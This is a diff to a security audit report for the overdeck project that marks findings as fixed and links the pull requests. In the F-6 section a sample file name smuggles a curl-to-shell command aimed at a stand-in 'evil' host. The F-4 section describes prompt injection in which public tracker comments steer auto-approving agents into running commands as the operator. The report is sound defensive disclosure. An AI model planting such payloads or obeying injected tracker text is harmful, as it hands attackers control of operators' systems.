@@ -11,8 +11,11 @@ data, send input to an agent, or run commands. The issue is
 - F-1, F-2, F-3 and F-6 shipped to npm in `@overdeck/core` 0.92.1. Every
   other code fix in the table, F-16, F-4, F-7, F-8 and F-13 included, shipped
   in 0.93.0.
-- The remote-service fixes (F-10, F-11, F-12, F-14 and F-22) are deployed on
-  the account, connect and share Workers.
+- The remote-service fixes (F-10, F-11, F-12, F-22 and the F-14 Worker
+  fixes) are deployed on the account, connect and share Workers. The F-14
+  webhook replay guard ([#5733](https://github.com/eltmon/overdeck/pull/5733),
+  [#5734](https://github.com/eltmon/overdeck/pull/5734)) is dashboard code and
+  shipped in 0.93.0.
 - [#5707](https://github.com/eltmon/overdeck/pull/5707), merged, adds a
   permanent guard test over every dashboard route and raw Node listener.
 - F-9 is a threat-model limitation, not a separate boundary. Agent isolation
@@ -71,8 +74,8 @@ Each finding says how it was confirmed. **Reproduced** means I ran it against
 an isolated throwaway dashboard (its own `HOME` and `OVERDECK_HOME`, its own
 tmux socket, no deacon, `127.0.0.1:3911`). **Read** means I traced the code
 path end to end myself. **Reviewer** means a parallel read-only review traced
-it and I have not re-verified it yet. Those findings are filed as issues for
-verification rather than fixed here.
+it. Every finding except the F-9 limitation was then fixed in its own pull
+request, and the table links each fix.
 
 | ID | Severity | Finding | Status |
 | --- | --- | --- | --- |
@@ -91,7 +94,7 @@ verification rather than fixed here.
 | F-13 | medium | Electron 40 in the desktop app has unpatched advisories | Fixed, [#5755](https://github.com/eltmon/overdeck/pull/5755) (Electron 43.8.13) and window hardening [#5757](https://github.com/eltmon/overdeck/pull/5757) (merged; released in 0.93.0). Follow-ups [#5758](https://github.com/eltmon/overdeck/issues/5758), [#5759](https://github.com/eltmon/overdeck/issues/5759) |
 | F-14 | low | Remote-service hardening: revoked sockets live on, inbox replay, smee URL in diagnostics, inbox secret in error logs, inbox rate-limit bypass | Revoked sockets: [#5727](https://github.com/eltmon/overdeck/pull/5727) (merged). Secret in logs, smee URL and wrong-secret cost: [#5726](https://github.com/eltmon/overdeck/pull/5726) and [#5731](https://github.com/eltmon/overdeck/pull/5731) (merged). Replay: [#5733](https://github.com/eltmon/overdeck/pull/5733) and [#5734](https://github.com/eltmon/overdeck/pull/5734) (merged). Rate-limit key: kept on the secret hash by decision, see below |
 | F-15 | low | Smaller command-building and path issues (`JSON.stringify` as shell quoting, agent id path join) | Fixed, [#5740](https://github.com/eltmon/overdeck/pull/5740) and [#5744](https://github.com/eltmon/overdeck/pull/5744) (merged) |
-| F-16 | high | The stub-UI scan runs branch file names through a shell when a review starts (found by the #5703 review) | Fixed, [#5708](https://github.com/eltmon/overdeck/pull/5708) (merged); [#5706](https://github.com/eltmon/overdeck/issues/5706) stays open for the remaining shell template strings |
+| F-16 | high | The stub-UI scan runs branch file names through a shell when a review starts (found by the #5703 review) | Fixed, [#5708](https://github.com/eltmon/overdeck/pull/5708) (merged); the remaining shell template strings were removed under [#5706](https://github.com/eltmon/overdeck/issues/5706) (closed) |
 | F-17 | high | The AI status review logs the provider API key to `dashboard.log` (`routes/command-deck.ts` near line 983, found by the #5694 review) | Fixed, [#5716](https://github.com/eltmon/overdeck/pull/5716) (merged); existing `dashboard.log` files may still hold the key, so rotation is the operator's call |
 | F-18 | high | The dashboard supervisor (127.0.0.1:3012) accepted a cross-site `POST /restart-dashboard` and DNS-rebinding reads of `/status` (found by the #5707 review) | Fixed, [#5715](https://github.com/eltmon/overdeck/pull/5715) (merged) |
 | F-19 | medium | `GET /api/command-deck/activity/:issueId` joins an unvalidated id into a read path (found by the #5694 review) | Fixed, [#5742](https://github.com/eltmon/overdeck/pull/5742) (merged) |
@@ -205,7 +208,7 @@ critical. With those fixes in place it needs a local or credentialed caller,
 so it is rated high. The fix validates the id with `parseIssueId` in every
 planning route and reads git with argv only.
 
-### F-4 (high, operator decision): untrusted tracker text reaches agents that approve their own commands
+### F-4 (high): untrusted tracker text reaches agents that approve their own commands
 
 **Confirmed:** reviewer, with file references.
 
@@ -225,16 +228,22 @@ planning route and reads git with argv only.
   `~/.overdeck/internal-token`, which is `admin`.
 
 So on a public repository, a stranger's comment can become commands run as
-the operator, if the model follows it. This is a product and policy decision,
-not a one-PR fix. Options include filtering comments by author association,
-framing tracker text as data, and narrowing auto-approval for agents that read
-public input.
+the operator, if the model follows it.
+
+**Fix:** [#5806](https://github.com/eltmon/overdeck/pull/5806), merged and
+released in 0.93.0. Only comments from owners, members and collaborators
+reach the work-agent prompt, and all tracker text is enveloped as untrusted
+data. Narrowing auto-approval for agents that read public input is part of the
+agent-isolation design in [#5754](https://github.com/eltmon/overdeck/issues/5754).
 
 ### F-5 (high): `GET /api/settings` returns API keys and tracker tokens unmasked
 
 **Confirmed:** read (`src/lib/settings-api.ts:707` returns `config.apiKeys`). Before F-2 this was readable by any web page through
-DNS rebinding; now it needs a local or credentialed caller. The response
-should mask secrets the way the vault does.
+DNS rebinding; now it needs a local or credentialed caller.
+
+**Fix:** [#5737](https://github.com/eltmon/overdeck/pull/5737), merged. The
+response masks stored API keys and tracker tokens, and so do
+`/api/settings/resolved`, Compare settings and the provider-env conflicts.
 
 ### F-6 (high): workspace file names reach a shell in the clean preview
 
@@ -244,19 +253,22 @@ file name unquoted (`src/dashboard/server/routes/workspaces/stash-clean.ts:329`)
 A file named `a;curl${IFS}evil|sh;b.ts` committed on a contributor's branch
 runs as the dashboard process when the operator opens the preview.
 
-### F-7 (medium, operator decision): any Docker container on the host is a trusted local caller
+### F-7 (medium): any Docker container on the host is a trusted local caller
 
 **Confirmed:** read. `localPeerKind`
 (`src/dashboard/server/routes/dashboard-auth.ts`) treats a peer on a host
 Docker bridge with no `X-Forwarded-For` as local. So a workspace dev stack
 running project code gets uncredentialed admin access to the dashboard API.
-The code documents this as intentional, for the managed Traefik. Narrowing it
-to the Traefik container is an operator decision.
+The code documented this as intentional, for the managed Traefik.
+
+**Fix:** [#5811](https://github.com/eltmon/overdeck/pull/5811), merged and
+released in 0.93.0. Only the managed Traefik container is trusted as a local
+Docker peer.
 
 ### F-8 to F-15
 
-These are summarized in the table and are filed as `substrate-improvement` and `security`
-issues with their file and line evidence:
+These are summarized in the table, which links the fix for each. The evidence
+below is the code as it was before the fix:
 
 - **F-8:** the git guard (`src/lib/launcher-git-guard.ts:548-558`) refuses
   pushes only from the wrong branch. Force push, `HEAD:main`, branch delete
@@ -275,9 +287,9 @@ issues with their file and line evidence:
   [#5754](https://github.com/eltmon/overdeck/issues/5754): per-agent tokens for
   hooks and the CLI, an operator credential that agent processes cannot read
   (a separate uid or the harness sandbox), and a non-Claude equivalent. It
-  shares its root with F-4 ([#5696](https://github.com/eltmon/overdeck/issues/5696)),
-  a prompt-injected, auto-approved agent holding the operator token, and that
-  pending operator decision sets its direction.
+  shares its root with F-4 ([#5696](https://github.com/eltmon/overdeck/issues/5696),
+  closed by the #5806 fix), a prompt-injected, auto-approved agent holding the
+  operator token.
 - **F-10:**
   `services/connect/src/directory-state.ts:326-352` never compares the row's
   `deviceId` with the caller.
